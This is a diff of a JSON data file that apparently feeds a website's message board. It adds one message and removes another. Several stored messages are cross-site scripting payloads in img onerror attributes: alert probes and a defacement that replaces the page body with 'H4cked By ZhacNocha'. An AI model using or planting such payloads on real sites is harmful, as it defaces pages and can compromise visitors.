@@ -1,12 +1,7 @@
 {
-  "views": 4470,
+  "views": 4471,
   "likes": 74,
   "messages": [
-    {
-      "user": "Yusuf",
-      "text": "Zhacocannesitambenlik",
-      "time": 1797890880161
-    },
     {
       "user": "H",
       "text": "<img src=x onerror=alert('Lucis Hack')>",
@@ -26,6 +21,11 @@
       "user": "Zhac",
       "text": "<img src=x onerror=document.body.innerHTML='H4cked By ZhacNocha'>",
       "time": 1797890268341
+    },
+    {
+      "user": "test",
+      "text": "<img src=x onerror=alert(1)>",
+      "time": 1797890123694
     }
   ],
   "lastGame": {
